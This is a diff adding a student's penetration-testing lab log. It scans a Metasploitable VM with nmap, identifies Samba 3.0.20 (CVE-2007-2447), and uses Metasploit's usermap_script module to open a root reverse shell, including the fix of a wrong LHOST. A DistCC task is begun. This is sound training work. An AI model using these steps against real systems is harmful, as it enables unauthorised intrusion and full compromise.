@@ -163,7 +163,8 @@ During this task, I learned:
 
 *Note: The backdoor was already present in the compromised vsftpd distribution. My testing triggered and validated the existing backdoor; I did not create it.*
 
-# Task 2 – 29 December 2026
+
+## Task 2 – 29 December 2026
 
 **Objective:** Identify and manually assess an SMB vulnerability.
 
@@ -171,6 +172,179 @@ During this task, I learned:
 2. Identify SMB ports (139 and 445).
 3. Find the SMB service version.
 4. Research known vulnerabilities (CVEs) for the identified version.
+5. Manually validate one vulnerability in the isolated lab.
+6. Collect evidence and document the findings.
+
+### 1. Service Discovery
+
+First, I scanned the target machine to identify running services and their versions.
+
+**Command:**
+
+```bash
+nmap -sV -p 139,445 <target-ip>
+```
+
+**Findings:**
+
+```text
+PORT    STATE SERVICE     VERSION
+139/tcp open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)
+445/tcp open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)
+
+MAC Address: 08:00:27:5D:B1:DA (Oracle VirtualBox virtual NIC)
+```
+
+After identifying the SMB service, I noticed that the same service was available on two ports: 139 and 445.
+
+The version displayed by Nmap was a range (3.X to 4.X), so I needed to identify the exact Samba version running on the target.
+
+I used the following Nmap script:
+
+```bash
+nmap --script smb-os-discovery -p 139 <target-ip>
+```
+
+**Result:**
+
+```text
+Host script results:
+| smb-os-discovery:
+|   OS: Unix (Samba 3.0.20-Debian)
+|   Computer name: metasploitable
+|   Domain name: localdomain
+|   FQDN: metasploitable.localdomain
+```
+
+Now I identified the Samba version as 3.0.20-Debian.
+
+### 2. Vulnerability Research
+
+After identifying the Samba version, I researched known vulnerabilities associated with it.
+
+I found the following CVE:
+
+- **CVE:** CVE-2007-2447
+- **Affected software:** Samba 3.0.20
+- **Vulnerability type:** Unauthenticated Remote Command Execution (RCE)
+- **Impact:** An attacker may execute commands remotely on the vulnerable server without valid authentication.
+
+### 3. Manual Vulnerability Validation
+
+I decided to validate the identified vulnerability using the Metasploit Framework.
+
+First, I selected the Samba usermap_script exploit.
+
+```text
+msf > use exploit/multi/samba/usermap_script
+```
+
+I configured the target IP and port.
+
+Initially, I entered the wrong target IP (`192.162.56.101` instead of `192.168.56.101`).
+
+I also tried port 139 and port 445, but the exploit did not create a session.
+
+**Initial result:**
+
+```text
+Exploit failed [unreachable]: Rex::ConnectionRefused
+Exploit completed, but no session was created.
+```
+
+After correcting the target IP, I still did not receive a session.
+
+Then I checked my Kali network configuration using:
+
+```bash
+ip route
+```
+
+I discovered that my Kali machine had two network interfaces:
+
+- `wlan0`: 192.168.1.10 (Wi-Fi)
+- `vboxnet0`: 192.168.56.1 (VirtualBox network)
+
+I was using my Wi-Fi IP as LHOST. I changed it to the VirtualBox network IP.
+
+**Correct LHOST:** 192.168.56.1
+
+After changing the LHOST, I executed the exploit again.
+
+**Result:**
+
+```text
+[*] Started reverse TCP double handler on 192.168.56.1:4444
+[*] Accepted the first client connection...
+[*] Accepted the second client connection...
+[*] Command shell session 1 opened
+(192.168.56.1:4444 -> 192.168.56.101:44847)
+```
+
+This time, Metasploit successfully created a command shell session.
+
+### 4. Manual Verification
+
+After obtaining the shell, I explored the target machine.
+
+I navigated to the `/home/msfadmin` directory and created a test folder named `test_smb`.
+
+I then executed the `id` command to check the current user privileges.
+
+**Command:**
+
+```bash
+id
+```
+
+**Output:**
+
+```text
+uid=0(root) gid=0(root)
+```
+
+This confirmed that I had obtained root-level access to the target machine without providing valid SMB credentials.
+
+### 5. Security Impact
+
+The vulnerability allows an unauthenticated remote attacker to execute commands on the affected machine.
+
+Potential impacts include:
+
+- Unauthorised remote access.
+- Remote command execution.
+- Root-level privileges.
+- Complete compromise of the target machine.
+- Potential access to sensitive files and system resources.
+
+### 6. Learning Outcomes
+
+During this task, I learned:
+
+1. How to identify SMB services and their versions using Nmap.
+2. How to identify SMB ports 139 and 445.
+3. How to use Nmap scripts to discover operating system and Samba information.
+4. How to research known vulnerabilities using CVE references.
+5. How to use Metasploit to validate a known Samba vulnerability.
+6. How LHOST and network interfaces affect reverse connections.
+7. How to verify the privileges obtained after exploitation.
+
+### 7. Task Status
+
+**Goal:** Complete the SMB vulnerability assessment and document the results.
+
+**Status:** Completed.
+
+**Key achievement:** Successfully identified and manually validated CVE-2007-2447 in the isolated Metasploitable lab and confirmed root-level access.
+
+# Task 3 – 30 December 2026
+
+**Objective:** Identify and manually assess a DistCC vulnerability.
+
+1. Identify whether port 3632 is open on the target.
+2. Identify the DistCC service and version.
+3. Research known vulnerabilities (CVEs) for the identified version.
+4. Understand how the identified vulnerability works.
 5. Manually validate one vulnerability in the isolated lab.
 6. Collect evidence and document the findings.
 
